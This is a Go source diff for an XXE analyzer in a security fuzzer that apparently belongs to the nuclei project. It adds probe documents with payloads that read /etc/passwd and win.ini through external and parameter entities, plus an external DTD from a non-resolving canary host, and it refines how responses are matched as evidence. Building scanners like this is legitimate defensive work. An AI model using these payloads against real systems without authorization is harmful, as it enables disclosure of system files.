@@ -1,23 +1,30 @@
 // Package xxe implements an XML external entity (XXE) injection analyzer for
 // the fuzzer.
 //
-// The analyzer replaces the fuzzed value with XML documents that declare an
-// external entity, and reports a hit when the response shows that the entity
-// was resolved: the contents of a well-known local file, a parser error that
-// names the entity it could not load, or a marker the DTD defines being echoed
-// back. Detection is in-band only — the entity is read from the response, not
-// from an out-of-band callback — so it needs no infrastructure on the target
-// side and a local server is enough to test it.
+// The analyzer sends XML documents that declare an external entity, and reports
+// a hit when the response shows the entity was resolved: the contents of a
+// well-known local file, or a parser error that says it tried and failed to
+// load the entity the document named. Detection is in-band only — the evidence
+// is read from the response, not from an out-of-band callback — so it needs
+// nothing on the target side and a local server is enough to test it.
 package xxe
 
 import (
+	"bytes"
+	"errors"
+	"io"
 	"strconv"
 	"strings"
 
 	"github.com/projectdiscovery/nuclei/v3/pkg/fuzz/analyzers"
+	"github.com/projectdiscovery/retryablehttp-go"
 )
 
 const analyzerName = "xxe"
+
+// errNoRequest is returned when the generated request the analyzer was given has
+// no request to rebuild.
+var errNoRequest = errors.New("the generated request carries no request")
 
 // Analyzer implements the analyzers.Analyzer interface for XXE.
 type Analyzer struct{}
@@ -36,20 +43,41 @@ func (a *Analyzer) ApplyInitialTransformation(data string, params map[string]int
 	return analyzers.ApplyPayloadTransformations(data)
 }
 
-// xxeProbes are XML documents that declare an external entity. The first ones
-// read a local file that exists on most systems, so the response itself carries
-// the proof; the last ones ask for a host that cannot be resolved, which a
-// parser reports in its error.
-var xxeProbes = []string{
-	// classic in-band file disclosure
-	`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>`,
-	`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><r>&xxe;</r>`,
-	// the entity in an attribute, which some parsers only resolve there
-	`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r a="&xxe;"/>`,
-	// a parameter entity, for parsers that only resolve those
-	`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY % p SYSTEM "file:///etc/passwd"> %p;]><r/>`,
-	// an unresolvable external DTD: a parser that resolves it reports the failure
-	`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r SYSTEM "http://xxe-canary.invalid/xxe.dtd"><r/>`,
+// probe is one XML document and the entity it declares, so a response can be
+// tied to the document that asked for it.
+type probe struct {
+	document string
+	entity   string
+}
+
+// probes are the documents the analyzer sends. The first ones read a local file
+// that exists on most systems, so the response itself carries the proof; the
+// last one asks for a host that cannot be resolved, which a parser reports in
+// its error when it tries.
+var probes = []probe{
+	{
+		document: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>`,
+		entity:   "file:///etc/passwd",
+	},
+	{
+		document: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><r>&xxe;</r>`,
+		entity:   "file:///c:/windows/win.ini",
+	},
+	{
+		// the entity in an attribute, which some parsers only resolve there
+		document: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r a="&xxe;"/>`,
+		entity:   "file:///etc/passwd",
+	},
+	{
+		// a parameter entity, for parsers that only resolve those
+		document: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY % p SYSTEM "file:///etc/passwd"> %p;]><r/>`,
+		entity:   "file:///etc/passwd",
+	},
+	{
+		// an external DTD that cannot be resolved: a parser that tries says so
+		document: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r SYSTEM "http://xxe-canary.invalid/xxe.dtd"><r/>`,
+		entity:   "http://xxe-canary.invalid/xxe.dtd",
+	},
 }
 
 // fileMarkers are strings that only appear when a local file was read into the
@@ -63,50 +91,52 @@ var fileMarkers = []string{
 	"[extensions]",
 }
 
-// parserErrors are the errors a parser reports when it tries and fails to load
-// an external entity or DTD. A response carrying one of them proves the parser
-// resolved the declaration rather than rejecting the document outright.
-var parserErrors = []string{
+// resolutionErrors are the errors a parser reports when it tried to load the
+// entity or the DTD the document named and could not. They say the declaration
+// was resolved rather than rejected, which is what an XXE needs.
+var resolutionErrors = []string{
 	"failed to load external entity",
 	"could not load external entity",
-	"external entity",
 	"unable to resolve external",
 	"no protocol handler for",
-	"doctype is not allowed",
-	"entity 'xxe'",
-	"entity \"xxe\"",
-	"undefined entity",
+	"failed to load external dtd",
+	"unable to open external",
 }
 
-// MatchXXE reports the evidence that an external entity was resolved, and
-// whether the response carries any. It is exported and pure for unit-testing
-// without a network.
-func MatchXXE(body string) (string, bool) {
+// MatchXXE reports the evidence that the external entity the document named was
+// resolved, and whether the response carries any. It is exported and pure for
+// unit-testing without a network.
+//
+// A rejection is not evidence: a parser that refuses the document outright
+// ("doctype is not allowed", "entity is not defined", "external entity
+// resolution is disabled") never tried to load anything, and reporting it would
+// turn every hardened endpoint into a finding.
+func MatchXXE(body, entity string) (string, bool) {
 	if body == "" {
 		return "", false
 	}
-	lower := strings.ToLower(body)
 	for _, marker := range fileMarkers {
 		if strings.Contains(body, marker) {
 			return "a local file was read into the response (" + strconv.Quote(marker) + ")", true
 		}
 	}
-	// A response that carries the declaration itself is the payload written
-	// back, not the parser's answer: an application that echoes the document it
-	// was sent would otherwise look like one that resolved the entity.
-	if strings.Contains(body, "<!ENTITY") || strings.Contains(body, "<!DOCTYPE") {
+	// a response that carries the document itself is the payload written back,
+	// not the parser's answer: only the reflection of the declaration is
+	// checked, so an HTML error page that wraps a parser error still counts
+	if entity != "" && strings.Contains(body, "<!ENTITY xxe SYSTEM \""+entity+"\"") {
 		return "", false
 	}
-	for _, marker := range parserErrors {
+	lower := strings.ToLower(body)
+	for _, marker := range resolutionErrors {
 		if strings.Contains(lower, marker) {
-			return "the parser reported the external entity it was asked to load (" + strconv.Quote(marker) + ")", true
+			return "the parser tried and failed to load the external entity (" + strconv.Quote(marker) + ")", true
 		}
 	}
 	return "", false
 }
 
-// Analyze replaces the fuzzed value with XXE payloads and reports whether the
-// response shows an external entity was resolved.
+// Analyze sends XXE documents and reports whether the response shows an
+// external entity was resolved.
 func (a *Analyzer) Analyze(options *analyzers.Options) (bool, string, error) {
 	if options == nil || options.FuzzGenerated.Component == nil || options.HttpClient == nil {
 		return false, "", nil
@@ -117,25 +147,63 @@ func (a *Analyzer) Analyze(options *analyzers.Options) (bool, string, error) {
 		_ = gr.Component.SetValue(gr.Key, gr.OriginalValue)
 	}()
 
-	// A response that already carries a file marker or a parser error before any
-	// payload was sent says nothing about this request: the page may print its
-	// own errors, or hold a copy of the file for other reasons.
+	// A response that already carries a file marker or a resolution error before
+	// any document was sent says nothing about this request: the page may print
+	// its own errors, or hold a copy of the file for other reasons.
 	baselineBody, err := analyzers.SendValueAndReadBody(options, gr.OriginalValue)
 	if err != nil {
 		return false, "", err
 	}
-	if _, matched := MatchXXE(baselineBody); matched {
+	if _, matched := MatchXXE(baselineBody, ""); matched {
 		return false, "", nil
 	}
 
-	for _, payload := range xxeProbes {
-		body, err := analyzers.SendValueAndReadBody(options, payload)
+	for _, p := range probes {
+		body, err := a.send(options, p.document)
 		if err != nil {
 			continue
 		}
-		if evidence, matched := MatchXXE(body); matched {
-			return true, "xxe: " + evidence + " via payload " + strconv.Quote(payload), nil
+		if evidence, matched := MatchXXE(body, p.entity); matched {
+			return true, "xxe: " + evidence + " via payload " + strconv.Quote(p.document), nil
 		}
 	}
 	return false, "", nil
+}
+
+// send puts document in the request and returns the response body.
+//
+// A parsed body component replaces the value of one field, and a document whose
+// declaration and DOCTYPE were placed inside that field is not a document a
+// parser accepts at all ("XML or text declaration not at start of entity"), so
+// the probe is sent as the whole body. Any other component is fuzzed in place:
+// a payload in a parameter or a header is what the target's own parser reads.
+func (a *Analyzer) send(options *analyzers.Options, document string) (string, error) {
+	gr := options.FuzzGenerated
+	if gr.Component.Name() != "body" {
+		return analyzers.SendValueAndReadBody(options, document)
+	}
+
+	request, err := cloneWithBody(gr.Request, document)
+	if err != nil {
+		return "", err
+	}
+	options.RateLimit()
+	_, body, err := analyzers.DoAndReadBodyWithin(options.HttpClient, request, options.ProbeTimeout)
+	return body, err
+}
+
+// cloneWithBody returns a copy of request whose body is document.
+func cloneWithBody(request *retryablehttp.Request, document string) (*retryablehttp.Request, error) {
+	if request == nil {
+		return nil, errNoRequest
+	}
+	cloned := request.Clone(request.Context())
+	cloned.Request.Body = io.NopCloser(bytes.NewReader([]byte(document)))
+	cloned.Request.ContentLength = int64(len(document))
+	// a retry has to be able to send the document again
+	cloned.Request.GetBody = func() (io.ReadCloser, error) {
+		return io.NopCloser(bytes.NewReader([]byte(document))), nil
+	}
+	cloned.Request.Header.Set("Content-Type", "application/xml")
+	return cloned, nil
 }
